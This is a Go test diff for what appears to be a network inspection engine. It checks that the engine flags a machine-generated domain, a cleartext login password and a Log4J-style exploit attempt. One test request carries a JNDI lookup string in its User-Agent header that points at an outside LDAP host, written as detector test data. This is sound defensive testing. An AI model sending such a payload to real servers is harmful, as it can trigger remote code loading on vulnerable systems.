@@ -339,3 +339,59 @@ func TestAllowance(t *testing.T) {
 		}
 	}
 }
+
+// httpFlow feeds a TCP handshake followed by an HTTP request, req, sent
+// in one segment per part.
+func httpFlow(e *Engine, client netip.AddrPort, req ...string) {
+	now := time.Now()
+	srv := netip.MustParseAddrPort("203.0.113.7:80")
+	ps := []Packet{
+		{Dir: DirOriginal, HwAddr: clientMAC, Data: netpkt.TCP(client, srv, clientISN, 0, netpkt.SYN, nil)},
+		{Dir: DirReply, Data: netpkt.TCP(srv, client, serverISN, clientISN+1, netpkt.SYN|netpkt.ACK, nil)},
+		{Dir: DirOriginal, HwAddr: clientMAC, Data: netpkt.TCP(client, srv, clientISN+1, serverISN+1, netpkt.ACK, nil)},
+	}
+	seq := uint32(clientISN + 1)
+	for _, part := range req {
+		ps = append(ps, Packet{Dir: DirOriginal, HwAddr: clientMAC, Data: netpkt.TCP(client, srv, seq, serverISN+1, netpkt.ACK|netpkt.PSH, []byte(part))})
+		seq += uint32(len(part))
+	}
+	for _, p := range ps {
+		p.Time = now
+		e.Handle(p)
+	}
+}
+
+func TestFlowRisks(t *testing.T) {
+	for _, tc := range []struct {
+		name string
+		feed func(*Engine, netip.AddrPort)
+		want ndpi.Risk
+	}{
+		{"machine-made name", func(e *Engine, c netip.AddrPort) { tlsFlow(t, e, c, "tqnvmfhkqzbx.com") }, ndpi.RiskDGADomain},
+		{"password in a form", func(e *Engine, c netip.AddrPort) {
+			httpFlow(e, c, "POST /login HTTP/1.1\r\nHost: cam.example\r\nUser-Agent: curl/8.0\r\n"+
+				"Content-Type: application/x-www-form-urlencoded\r\nContent-Length: 30\r\n\r\n",
+				"user=sam&password=hunter2&go=1")
+		}, ndpi.RiskClearTextPassword},
+		{"Log4J user agent", func(e *Engine, c netip.AddrPort) {
+			httpFlow(e, c, "GET / HTTP/1.1\r\nHost: shop.example\r\nUser-Agent: jndi:ldap://203.0.113.9/a\r\n\r\n")
+		}, ndpi.RiskPossibleExploit},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			e, got := newEngine(t, mustPolicy(t, ""))
+			tc.feed(e, netip.MustParseAddrPort("192.168.1.10:50001"))
+			e.Drain()
+			if len(*got) != 1 || !(*got)[0].Risk.Has(tc.want) {
+				t.Fatalf("decisions = %+v, want one with risk %v", *got, tc.want)
+			}
+		})
+	}
+	e, got := newEngine(t, mustPolicy(t, ""))
+	tlsFlow(t, e, netip.MustParseAddrPort("192.168.1.10:50001"), "en.wikipedia.org")
+	e.Drain()
+	for _, d := range *got {
+		if d.Risk.Has(ndpi.RiskDGADomain) || d.Risk.Has(ndpi.RiskPossibleExploit) || d.Risk.Has(ndpi.RiskClearTextPassword) {
+			t.Errorf("ordinary flow has risks %v", d.Risk.List())
+		}
+	}
+}
